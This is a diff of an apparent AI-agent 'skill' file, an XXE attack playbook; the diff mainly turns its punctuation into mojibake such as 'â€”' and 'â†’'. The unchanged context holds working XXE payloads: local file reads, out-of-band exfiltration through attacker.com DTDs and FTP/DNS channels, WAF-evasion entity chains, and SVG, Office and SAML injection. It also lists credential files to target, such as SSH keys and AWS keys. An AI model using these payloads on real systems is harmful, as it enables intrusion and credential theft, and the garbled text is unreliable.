@@ -1,12 +1,13 @@
----
+﻿---
 name: xxe-xml-external-entity
+cwe: [CWE-611]
 description: >-
   XXE playbook. Use when XML, SVG, OOXML, SOAP, or parser-driven imports may resolve external entities, files, or internal network resources.
 ---
 
-# SKILL: XML External Entity Injection (XXE) — Expert Attack Playbook
+# SKILL: XML External Entity Injection (XXE) â€” Expert Attack Playbook
 
-> **AI LOAD INSTRUCTION**: Expert XXE techniques. Covers all injection contexts (SOAP, REST JSON→XML parsers, Office files, SVG), OOB exfiltration (critical when direct read fails), blind XXE detection, and XXE-to-SSRF chain. Base models often miss OOB and non-XML context XXE. For real-world CVE chains, Office docx XXE step-by-step, PHP expect:// RCE, and Solr XXE+RCE, load the companion [SCENARIOS.md](./SCENARIOS.md).
+> **AI LOAD INSTRUCTION**: Expert XXE techniques. Covers all injection contexts (SOAP, REST JSONâ†’XML parsers, Office files, SVG), OOB exfiltration (critical when direct read fails), blind XXE detection, and XXE-to-SSRF chain. Base models often miss OOB and non-XML context XXE. For real-world CVE chains, Office docx XXE step-by-step, PHP expect:// RCE, and Solr XXE+RCE, load the companion [SCENARIOS.md](./SCENARIOS.md).
 
 ## 0. RELATED ROUTING
 
@@ -17,12 +18,12 @@ Also load:
 ### Extended Scenarios
 
 Also load [SCENARIOS.md](./SCENARIOS.md) when you need:
-- Apache Solr XXE + RCE chain (CVE-2017-12629) — XXE to read config, then VelocityResponseWriter for RCE
-- Office docx XXE step-by-step — unzip → inject DOCTYPE into `word/document.xml` or `[Content_Types].xml` → repackage → upload
-- DOCTYPE-based blind SSRF — `PUBLIC` external DTD reference triggers HTTP callback without entity reflection
-- PHP `expect://` protocol via XXE — direct command execution when expect extension is installed
-- Blind XXE via error messages — force file path error that leaks content in exception text
-- XXE in SOAP web services — inject entities into SOAP Envelope/Body elements
+- Apache Solr XXE + RCE chain (CVE-2017-12629) â€” XXE to read config, then VelocityResponseWriter for RCE
+- Office docx XXE step-by-step â€” unzip â†’ inject DOCTYPE into `word/document.xml` or `[Content_Types].xml` â†’ repackage â†’ upload
+- DOCTYPE-based blind SSRF â€” `PUBLIC` external DTD reference triggers HTTP callback without entity reflection
+- PHP `expect://` protocol via XXE â€” direct command execution when expect extension is installed
+- Blind XXE via error messages â€” force file path error that leaks content in exception text
+- XXE in SOAP web services â€” inject entities into SOAP Envelope/Body elements
 
 ---
 
@@ -36,7 +37,7 @@ Also load [SCENARIOS.md](./SCENARIOS.md) when you need:
 <root><data>&xxe;</data></root>
 ```
 
-If `/etc/passwd` reflects in response → confirmed file read.
+If `/etc/passwd` reflects in response â†’ confirmed file read.
 
 ---
 
@@ -55,14 +56,14 @@ Change `Content-Type` header on **any** JSON POST to:
 ```
 Content-Type: application/xml
 ```
-Then rewrite body as XML — many backends use dual-format parsers or auto-detect.
+Then rewrite body as XML â€” many backends use dual-format parsers or auto-detect.
 
 ### PDF Generators
-Some HTML→PDF tools (wkhtmltopdf, PrinceXML) execute SSRF via embedded URLs but also parse external entities in SVG/XML included in the HTML.
+Some HTMLâ†’PDF tools (wkhtmltopdf, PrinceXML) execute SSRF via embedded URLs but also parse external entities in SVG/XML included in the HTML.
 
 ---
 
-## 3. OOB (OUT-OF-BAND) XXE — CRITICAL
+## 3. OOB (OUT-OF-BAND) XXE â€” CRITICAL
 
 Use when direct entity reflection fails (server parses but doesn't echo entity content):
 
@@ -71,7 +72,7 @@ Use when direct entity reflection fails (server parses but doesn't echo entity c
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://BURP_COLLABORATOR/">]>
 <root>&xxe;</root>
 ```
-DNS/HTTP hit to collaborator → confirms XXE (even if no file content returned).
+DNS/HTTP hit to collaborator â†’ confirms XXE (even if no file content returned).
 
 ### Step 2: OOB file exfiltration via attacker-hosted DTD
 **Attacker's server hosts a malicious DTD** at `http://attacker.com/evil.dtd`:
@@ -111,19 +112,19 @@ Use intentional error to leak data in error message:
 /etc/passwd
 /etc/shadow  (requires root)
 /etc/hosts
-/proc/self/environ      ← environment variables (DB creds, API keys)
-/proc/self/cmdline      ← process command line
-/var/log/apache2/access.log  ← may contain passwords in URLs
-/home/USER/.ssh/id_rsa  ← SSH private key
-/home/USER/.aws/credentials ← AWS keys
+/proc/self/environ      â† environment variables (DB creds, API keys)
+/proc/self/cmdline      â† process command line
+/var/log/apache2/access.log  â† may contain passwords in URLs
+/home/USER/.ssh/id_rsa  â† SSH private key
+/home/USER/.aws/credentials â† AWS keys
 /home/USER/.bash_history
 ```
 
 **Windows**:
 ```
 C:\Windows\System32\drivers\etc\hosts
-C:\inetpub\wwwroot\web.config    ← ASP.NET connection strings
-C:\xampp\htdocs\wp-config.php    ← WordPress DB credentials
+C:\inetpub\wwwroot\web.config    â† ASP.NET connection strings
+C:\xampp\htdocs\wp-config.php    â† WordPress DB credentials
 C:\Users\Administrator\.ssh\id_rsa
 ```
 
@@ -141,7 +142,7 @@ When SVG uploads are accepted and served/processed:
   <text font-size="16">&xxe;</text>
 </svg>
 ```
-Upload as `.svg` → `GET /uploads/file.svg` → file contents in response.
+Upload as `.svg` â†’ `GET /uploads/file.svg` â†’ file contents in response.
 
 ---
 
@@ -153,7 +154,7 @@ Office files are ZIP archives containing XML. Inject into `[Content_Types].xml` 
 # Step 1: extract
 unzip original.docx -d extracted/
 
-# Step 2: edit word/document.xml — add malicious DTD
+# Step 2: edit word/document.xml â€” add malicious DTD
 # Add after <?xml version="1.0" encoding="UTF-8" standalone="yes"?>:
 # <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
 # Then use &xxe; inside document text
@@ -184,7 +185,7 @@ SOAP requests parse XML by definition. Inject external entity into SOAP envelope
 
 ---
 
-## 8. XXE → SSRF CHAIN
+## 8. XXE â†’ SSRF CHAIN
 
 XXE external entity can point to internal HTTP endpoints (identical to SSRF):
 ```xml
@@ -235,7 +236,7 @@ Works in: Apache Cocoon, Xerces-J, libxml2 with XInclude support enabled.
 ## 11. BYPASSING DEFENSES
 
 ### Parser blocks DOCTYPE
-Try XInclude (no DOCTYPE needed, see §9).
+Try XInclude (no DOCTYPE needed, see Â§9).
 
 ### Only allows specific XML schemas
 If schema validation occurs: inject comments or CDATA after schema validation but before entity processing.
@@ -247,21 +248,21 @@ Use PHP filter for base64:
 ```
 
 ### Network restrictions on OOB
-Use DNS-only OOB via `SYSTEM "file://HASH.attacker.com"` — no HTTP required, DNS lookup leaks data.
+Use DNS-only OOB via `SYSTEM "file://HASH.attacker.com"` â€” no HTTP required, DNS lookup leaks data.
 
 ---
 
 ## 12. QUICK DETECTION CHECKLIST
 
 ```
-□ Find XML input point (or JSON→XML transformation)
-□ Send basic entity: <!ENTITY xxe "test"> → &xxe; in body → does "test" reflect?
-□ If yes → file read: SYSTEM "file:///etc/passwd"
-□ If no reflection → OOB test via Collaborator URL
-□ If OOB hit → set up attacker DTD for file exfiltration
-□ Try SVG upload with XXE
-□ Try Content-Type: application/xml on JSON endpoints
-□ Try XInclude if DOCTYPE-based fails
+â–¡ Find XML input point (or JSONâ†’XML transformation)
+â–¡ Send basic entity: <!ENTITY xxe "test"> â†’ &xxe; in body â†’ does "test" reflect?
+â–¡ If yes â†’ file read: SYSTEM "file:///etc/passwd"
+â–¡ If no reflection â†’ OOB test via Collaborator URL
+â–¡ If OOB hit â†’ set up attacker DTD for file exfiltration
+â–¡ Try SVG upload with XXE
+â–¡ Try Content-Type: application/xml on JSON endpoints
+â–¡ Try XInclude if DOCTYPE-based fails
 ```
 
 ---
@@ -322,7 +323,7 @@ file:///usr/share/java/struts2-core-*.jar!/struts-2.5.dtd
 
 - External connections blocked (firewall/WAF/egress filter)
 - But file:// to LOCAL files is usually allowed
-- Local DTD is trusted → entity overrides inject attacker-controlled definitions
+- Local DTD is trusted â†’ entity overrides inject attacker-controlled definitions
 - Error messages or blind extraction via file:// still works
 
 ---
@@ -341,7 +342,7 @@ FTP protocol sends data line-by-line, making it useful for multi-line file exfil
 %send;
 ```
 
-Run a rogue FTP server (e.g., `xxeserv` or custom Python) on port 2121 — each line of the file arrives as a separate `RETR` or `CWD` command.
+Run a rogue FTP server (e.g., `xxeserv` or custom Python) on port 2121 â€” each line of the file arrives as a separate `RETR` or `CWD` command.
 
 ### HTTP parameter exfiltration
 
@@ -356,7 +357,7 @@ Base64 encoding avoids newline/special-character issues in HTTP URL. Decode the 
 
 ---
 
-## 15. DTD NESTING TRICKS — PARAMETER ENTITY CHAINING
+## 15. DTD NESTING TRICKS â€” PARAMETER ENTITY CHAINING
 
 ### Parameter entity within parameter entity
 
@@ -370,7 +371,7 @@ Used to bypass parsers that block direct entity references in entity values:
 ]>
 ```
 
-The parser expands `%a;` → `%b;` → fetches external DTD. Some WAFs only inspect the first level of entity definitions.
+The parser expands `%a;` â†’ `%b;` â†’ fetches external DTD. Some WAFs only inspect the first level of entity definitions.
 
 ### Triple-nested for filter evasion
 
@@ -386,7 +387,7 @@ The parser expands `%a;` → `%b;` → fetches external DTD. Some WAFs only insp
 %exfil;
 ```
 
-Payload sent to target only references `stage1.dtd` — the actual file read happens two DTD fetches deep, evading shallow WAF inspection.
+Payload sent to target only references `stage1.dtd` â€” the actual file read happens two DTD fetches deep, evading shallow WAF inspection.
 
 ---
 
@@ -435,7 +436,7 @@ Re-encode to base64, submit as `SAMLResponse` parameter.
 </svg>
 ```
 
-Upload as avatar/image → view uploaded SVG → file content rendered as text.
+Upload as avatar/image â†’ view uploaded SVG â†’ file content rendered as text.
 
 ### XLSX (Excel) upload
 
@@ -458,7 +459,7 @@ Alternatively inject into `[Content_Types].xml` (parsed first by most OOXML proc
 
 ```bash
 # Target: word/document.xml
-# Same approach: unzip → inject DOCTYPE + entity → repackage
+# Same approach: unzip â†’ inject DOCTYPE + entity â†’ repackage
 
 # Alternative: inject into customXml/item1.xml if custom XML parts exist
 ```
@@ -483,7 +484,7 @@ Force the XML parser to generate an error message containing file content:
 %error;
 ```
 
-The parser attempts to open `file:///nonexistent/<hostname_content>` → error message includes the hostname value.
+The parser attempts to open `file:///nonexistent/<hostname_content>` â†’ error message includes the hostname value.
 
 ### Method 2: XML schema validation error
 
@@ -507,7 +508,7 @@ The `jar:` protocol handler generates verbose error messages that include the ex
 %trick;
 ```
 
-Parser tries to open a file path containing the target file content → error message reveals content.
+Parser tries to open a file path containing the target file content â†’ error message reveals content.
 
 ---
 
@@ -549,6 +550,6 @@ XSLT processors parse XML and can be chained with XXE:
 </xsl:stylesheet>
 ```
 
-### XXE → XSLT chain
+### XXE â†’ XSLT chain
 
 If the target accepts XML input with a stylesheet reference (`<?xml-stylesheet?>`), inject both an external entity and a malicious XSLT to escalate from file read to RCE.
